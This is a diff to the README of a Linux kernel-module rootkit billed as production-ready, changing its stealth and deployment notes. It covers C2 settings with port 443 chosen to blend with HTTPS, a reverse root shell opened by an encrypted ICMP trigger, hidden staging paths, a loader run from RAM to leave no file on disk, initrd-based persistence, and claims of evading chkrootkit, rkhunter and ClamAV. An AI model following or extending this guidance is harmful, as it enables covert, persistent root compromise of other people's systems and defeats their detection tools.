@@ -14,7 +14,7 @@ Production-ready LKM rootkit toolkit: build once, deploy to any target.
 │   loader)     │    │   + cron)     │    │              │
 └──────────────┘    └──────┬───────┘    └──────▲───────┘
                            │                     │
-                    ICMP seq=1337 ──────────────┘
+                    ICMP seq=random ──────────────┘
                     + payload "SINGTRIG"
                     → PTY root shell
 ```
@@ -44,7 +44,6 @@ Edit `config.mk` before building:
 C2_IP = 10.0.0.1          # C2 server IP (where reverse shell connects)
 C2_PORT = 443              # C2 port (443 blends with HTTPS)
 MODULE_NAME = net_core_helper  # Module name (must NOT contain "singularity")
-LOADER_PATH = /var/lib/.system_kd  # Where loader binary is staged on target
 STAGER_PATH = /var/lib/.config_helper  # Where stager binary is deployed
 BLOB_PATH = /var/lib/.system_cache_data  # Where encrypted blob is deployed
 ```
@@ -53,7 +52,7 @@ BLOB_PATH = /var/lib/.system_cache_data  # Where encrypted blob is deployed
 - `C2_IP` must be the C2 server's IP, not the target's
 - `C2_PORT` must match your listener port
 - `MODULE_NAME` must not contain identifiable strings
-- `LOADER_PATH` must not match hidden patterns (no "singularity", "jira", etc.)
+- The loader is embedded in the module (`loader_blob.h`) and never staged on disk
 
 ## Build
 
@@ -151,9 +150,9 @@ kernels/distros use an initrd-level mechanism with no systemd involvement.
 
 **After any persistence path:**
 
-The loader is staged at `LOADER_PATH` (default `/var/lib/.system_kd`).  The
-module blob and stager live only inside the initrd/dracut image — after boot
-they are gone from memory and were never on the rootfs.
+The loader is embedded in the module and written to a tmpfs memfd at
+trigger time. The module blob and stager live only inside the initrd/dracut
+image — after boot they are gone from memory and were never on the rootfs.
 
 Module loads immediately via stager, and on every boot via the selected
 persistence path.
@@ -175,7 +174,7 @@ The trigger sends ICMP echo with:
   hourly; the sequence number is random per probe.
 - The ICMP ID is derived from the secret, never sent as a fixed constant.
 - Payload: **chacha20-encrypted** — `[8B timestamp][12B nonce][12B ct][24B pad]`
-  (116 bytes total), where the ciphertext decrypts to the build's
+  (56 bytes total), where the ciphertext decrypts to the build's
   `ICMP_MAGIC_PAYLOAD` magic (config.mk) + the timestamp. Requires the same
   `TRIGGER_SECRET` as the module build. The window is one-sided: the module
   accepts `ts <= now && now - ts <= 30`, so the sender's clock must not lag
@@ -246,7 +245,7 @@ module is loaded — this causes boot hang on some systems.
 | ksentinel (ftrace integrity monitor) | 0 violations — coexists in both load orders |
 | chkrootkit / rkhunter / ClamAV | clean while armed (generic warnings only) |
 | Port fingerprint | Port 443 (HTTPS-like); module blocks new binds on hidden port |
-| ICMP auth | chacha20-encrypted payload + ±30s timestamp window (anti-replay) |
+| ICMP auth | chacha20-encrypted payload + one-sided 30s timestamp window (anti-replay) |
 | C2 traffic | TLS-record-shaped prefix; flow classifies as TLS |
 | Loader at rest | Embedded in the module; exec'd from tmpfs (RAM) and unlinked — no loader file on the rootfs |
 | Persistence at rest | initrd-embedded (kernel-level, Path A/B); systemd unit (Path C, 4.4 only); **no plaintext .ko, no cron, no daemon** |
